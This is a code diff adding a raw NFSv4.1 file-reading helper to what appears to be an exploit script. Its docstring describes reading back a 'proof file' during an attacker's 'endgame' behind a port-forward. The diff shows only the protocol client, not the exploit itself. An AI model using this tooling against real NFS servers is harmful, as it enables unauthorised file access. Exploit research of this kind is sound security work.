@@ -79,6 +79,83 @@ def open_fh(clid, owner):
             + opaque(owner) + p32(0) + p32(4))
 
 
+def read_file(host, port, path, timeout=15.0, cached=CACHED):
+    """Read one server-side file back over a fresh NFSv4.1 client.
+
+    `path` is server-absolute, e.g. b"/srv/nfs/shared/p".  Used by the
+    endgame when the attacker is not on the server (host-side run behind a
+    port-forward): the proof file lives on the server, not in the attacker's
+    mount namespace.
+    """
+    if isinstance(path, str):
+        path = path.encode()
+    comps = [c for c in path.split(b"/") if c]
+    nf = NFS(host, port)
+    nf.s.settimeout(timeout)
+    try:
+        def putfh(f): return p32(OP_PUTFH) + opaque(f)
+        r = nf.call(compound(b"", [
+            p32(OP_EXCHANGE_ID) + p64(int.from_bytes(os.urandom(8), "big"))
+            + opaque(b"rd-" + os.urandom(4).hex().encode())
+            + p32(0) + p32(0) + p32(0)]))
+        st, ops = walk(r)
+        if not ops or ops[0][1] != 0:
+            raise RuntimeError("EXCHANGE_ID: %s %s" % (st, ops))
+        clid = struct.unpack_from(">Q", r, ops[0][2])[0]
+        r = nf.call(compound(b"", [create_session(clid, 1, cached, 4)]))
+        st, ops = walk(r)
+        if not ops or ops[0][1] != 0:
+            raise RuntimeError("CREATE_SESSION: %s %s" % (st, ops))
+        carrier = r[ops[0][2]:ops[0][2] + 16]
+        nf.call(compound(b"", [sequence(carrier, 1, 0, 0), p32(58) + p32(0)]))
+        r = nf.call(compound(b"R", [sequence(carrier, 2, 0, 0),
+                                    p32(OP_PUTROOTFH)]
+                             + [p32(OP_LOOKUP) + opaque(c) for c in comps]
+                             + [p32(OP_GETFH)]), AUTH_UNIX)
+        st, ops = walk(r)
+        fh = next((r[o + 4:o + 4 + u32(r, o)] for n, s, o in ops
+                   if n == OP_GETFH and not s), None)
+        if not fh:
+            raise RuntimeError("lookup %r: %s %s"
+                               % (b"/".join(comps), st, ops))
+        r = nf.call(compound(b"O", [sequence(carrier, 3, 0, 0), putfh(fh),
+                                    open_fh(clid, b"reader")]), AUTH_UNIX)
+        st, ops = walk(r)
+        stateid = next((r[o:o + 16] for n, s, o in ops if n == OP_OPEN and not s), None)
+        if not stateid:
+            raise RuntimeError("OPEN: %s %s" % (st, ops))
+        out, seqid, off = b"", 4, 0
+        while True:
+            # READ uses the CURRENT filehandle, which does not persist across
+            # COMPOUNDs: re-select it in every READ request.
+            r = nf.call(compound(b"RD", [sequence(carrier, seqid, 0, 0),
+                                         putfh(fh),
+                                         p32(OP_READ) + stateid + p64(off)
+                                         + p32(4096)]), AUTH_UNIX)
+            seqid += 1
+            st, ops = walk(r)
+            data, eof = b"", False
+            for n, s, o in ops:
+                if n == OP_READ and s:
+                    raise RuntimeError("READ: %s %s" % (st, ops))
+                if n == OP_READ and not s:
+                    eof = bool(u32(r, o))
+                    ln = u32(r, o + 4)
+                    data = r[o + 8:o + 8 + ln]
+            if not data:
+                break
+            out += data
+            off += len(data)
+            if eof or len(out) > (1 << 20):
+                break
+        return out
+    finally:
+        try:
+            nf.s.close()
+        except Exception:
+            pass
+
+
 class NFS:
     def __init__(self, host, port):
         self.s = socket.create_connection((host, port), timeout=10)
